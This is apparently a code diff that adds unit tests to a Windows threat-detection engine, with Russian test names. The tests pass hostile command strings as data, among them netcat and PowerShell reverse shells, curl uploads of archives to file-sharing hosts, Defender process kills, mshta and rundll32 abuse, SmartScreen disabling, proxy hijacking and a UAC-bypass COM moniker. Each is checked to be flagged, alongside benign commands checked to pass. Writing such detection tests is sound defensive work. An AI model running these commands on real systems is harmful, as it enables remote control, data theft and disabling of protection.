@@ -478,7 +478,39 @@ def fresh_tests():
             ("LOCKS", "reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System /v EnableSmartScreen /t REG_DWORD /d 0 /f", "reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System /v EnableSmartScreen /t REG_DWORD /d 1 /f")):
         check("приём " + code, code in cmd(bad), cmd(bad))
         check("обычная команда вместо " + code, code not in cmd(good), cmd(good))
+    # порядок слов, большие и маленькие буквы, похожие имена
+    for code, cs in {"TUNNEL": ("ssh -R 8080:127.0.0.1:80 u@h.example", "msiexec /qn /i ScreenConnect.msi", "msiexec /i ScreenConnect.msi /qn"),
+                     "REMOTE": ("nc -e cmd.exe 192.0.2.1 4444", "ncat.exe 192.0.2.1 4444 -e powershell"),
+                     "AV_KILL": ("taskkill /f /im MsMpEng.exe", "Stop-Process -Name avp"),
+                     "UPLOAD": ("curl https://gofile.io/uploadFile -F file=@a.zip", "curl -Ffile=@a.zip https://file.io", "curl -T a.zip http://192.0.2.7/x"),
+                     "LOL_RUN": ("mshta https://a.example/x.hta", "rundll32.exe C:\\a\\p.png Main", "control.exe C:\\Users\\Public\\a.cpl"),
+                     "ROOT_CERT": ("certutil /addstore root a.cer",)}.items():
+        for c in cs:
+            check("другая запись: " + c, code in cmd(c), cmd(c))
+    for c in ("curl -s -f http://127.0.0.1:8080/health", "curl -f -o u.zip http://192.168.1.5/u.zip", "C:\\Apps\\FanControl.exe -c %APPDATA%\\fan.json", "Get-AccessControl %TEMP%\\a",
+              "Get-Process -Name MsMpEng", "nc -l 80", "ssh -r a", "ssh user@host ls", "taskkill /f /im notepad.exe", "msiexec /i ScreenConnect.msi", "rundll32 shell32.dll,Control_RunDLL a.cpl",
+              "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList\" /v a /t REG_DWORD /d 0x1 /f", "expand a.cab -F:* C:\\t"):
+        got = cmd(c) - {"UNSIGNED", "KILL", "L_DOWNLOAD"}
+        check("обычная команда без тревоги: " + c, not got, got)
+
+    def reg(k, v, d):
+        return J.rules.registry_code(k, v, d)
+    ie = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings"
+    sm = "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager"
+    for k, v, d, want in ((ie, "ProxyServer", "127.0.0.1:8888", False), (ie, "ProxyServer", "http=127.0.0.1:80;https=evil.example:443", True), (ie, "ProxyServer", "127.evil.example:80", True),
+                          (ie, "ProxyServer", " 192.0.2.4:8080", True), (ie, "ProxyServer", "localhost:3128", False), (ie, "AutoConfigURL", "http://127.0.0.1:9090/pac", False),
+                          (ie, "AutoConfigURL", "http://a.example/p.pac", True), (sm, "PendingFileRenameOperations", "\\??\\C:\\Temp\\presets.tmp", False),
+                          (sm, "PendingFileRenameOperations", "\\??\\C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MsMpEng.exe", True)):
+        check(f"реестр: {v}={d}", bool(reg(k, v, d)) == want, reg(k, v, d))
+    import time as _t
+    t0 = _t.time()
+    J.rules.whole("\n" * 200000 + "a\n#")
+    check("пустые строки не вешают разбор", _t.time() - t0 < 2, round(_t.time() - t0, 1))
+    check("просто запрос страницы — не отправка", "DOC_SEND" not in level(("read", "c:\\d\\a.docx"), ("read", "c:\\d\\b.jpg"), ("read", "c:\\d\\c.pdf"), ("http", "GET", "http://a.example/"))[1])
+    check("снимок экрана после отправки", "SCREEN" not in level(("net_send", 500), ("screenshot",))[1])
     W = J.rules.whole
+    check("слово cmd в имени", not W("$myCmd=1\n$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()"))
+    check("клавиша Esc и журнал", not W("[U]::GetAsyncKeyState(27)\n'x' | Out-File log.txt"))
     check("обратное соединение", W("$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()\niex $d") == [("REMOTE", "обратное соединение")])
     check("просто проверка порта", not W("$c = New-Object Net.Sockets.TcpClient\n$c.Connect('a',80)"))
     check("примечания не считаются", not W("# iex\n$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()"))
@@ -508,7 +540,11 @@ def fresh_tests():
     check("документ ушёл в интернет", level(("leak", "c:\\d\\a.docx"))[0] == "suspicious")
     check("снимок экрана и отправка", "SCREEN" in level(("screenshot",), send)[1])
     check("снимок экрана без отправки", level(("screenshot",))[0] == "clean")
-    check("тайные права через COM", "UAC_SKIP" in level(("moniker", "Elevation:Administrator!new:{1}"))[1])
+    check("тайные права через COM", "UAC_SKIP" in level(("moniker", "Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}"))[1])
+    k = J.Case()
+    k.add("YARA_AUTO", "MALPEDIA_Win_X_Auto")
+    k.add("UNSIGNED")
+    check("одно автоматическое правило не делает файл подозрительным", k.verdict()[0] == "clean", k.verdict())
     c = pc.catalog()
     check("каталог компонентов Windows находится", c is None or (c.lower().endswith(".clb") and os.path.getsize(c) > 0), c)
     check("список адресов Windows", "HOSTS" in level(("write_open", "C:\\Windows\\System32\\drivers\\etc\\hosts", 2))[1])
